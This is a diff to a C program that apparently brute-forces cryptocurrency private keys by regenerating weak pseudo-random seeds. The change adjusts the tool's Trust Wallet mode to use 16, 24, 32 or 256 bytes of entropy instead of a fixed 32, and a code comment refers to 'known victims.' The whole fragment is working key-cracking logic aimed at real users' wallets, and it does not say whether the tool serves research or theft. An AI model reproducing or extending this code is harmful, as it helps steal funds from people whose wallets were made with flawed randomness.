@@ -811,7 +811,7 @@ int main(int argc, char **argv) {
 #endif
     {
         secp256k1_context *ctx = secp256k1_context_create(SECP256K1_CONTEXT_SIGN);
-        unsigned char ent[32], seed[64];
+        unsigned char ent[256], seed[64];
 #ifdef _OPENMP
         #pragma omp for schedule(static)
 #endif
@@ -968,14 +968,20 @@ int main(int argc, char **argv) {
                 else if (mtlow_direct) { mt_bytes_low(s, ent, 32); tag = "mtlow_direct"; }
                 else if (msvc_direct) { msvc_bytes(s, ent, 32); tag = "msvc"; }
                 else if (net_direct) { net_bytes(s, ent, 32); tag = "net"; }
-                else if (is_twmk) { mt_bytes_low(s, ent, 32); tag = "twmk"; }
+                /* Trust Wallet ec-new range: the BIP32 seed is the raw MT
+                 * low-byte entropy and its length is the wallet's entropy
+                 * size (16/24/32/256 bytes; 92/96 known victims are 192-bit
+                 * = 24 bytes).  Honour eb instead of hardcoding 32. */
+                else if (is_twmk) { mt_bytes_low(s, ent, eb > 0 && eb <= 256 ? eb : 32); tag = "twmk"; }
                 else mt_bytes(s, ent, 32);
                 if (is_direct) {
                     check_priv(ctx, s, "direct", ent);
                 } else if (lcg_direct || glibc_direct || java_direct || php_direct || mtlow_direct || msvc_direct || net_direct) {
                     check_priv(ctx, s, tag, ent);
                 } else {
-                    unsigned char I[64]; hmac512((const unsigned char*)"Bitcoin seed", 12, ent, 32, I);
+                    unsigned char I[64];
+                    int elen = (is_twmk && eb > 0 && eb <= 256) ? eb : 32;
+                    hmac512((const unsigned char*)"Bitcoin seed", 12, ent, elen, I);
                     check_priv(ctx, s, is_twmk ? "twmk" : "masterkey", I);
                 }
             } else {
